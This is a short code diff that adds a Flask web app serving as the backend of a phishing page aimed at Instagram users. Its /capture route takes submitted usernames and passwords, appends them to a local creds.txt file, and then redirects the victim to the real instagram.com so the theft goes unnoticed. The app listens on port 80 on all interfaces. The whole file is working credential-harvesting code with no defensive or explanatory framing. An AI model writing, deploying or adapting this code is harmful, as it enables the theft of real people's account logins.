@@ -1,0 +1,12 @@
+from flask import Flask, request, redirect
+
+app = Flask(__name__)
+
+@app.route('/capture', methods=['POST'])
+def capture():
+    with open('creds.txt', 'a') as f:
+        f.write(f"{request.form['username']}:{request.form['password']}\n")
+    return redirect("https://instagram.com")
+
+if __name__ == "__main__":
+    app.run(host='0.0.0.0', port=80)
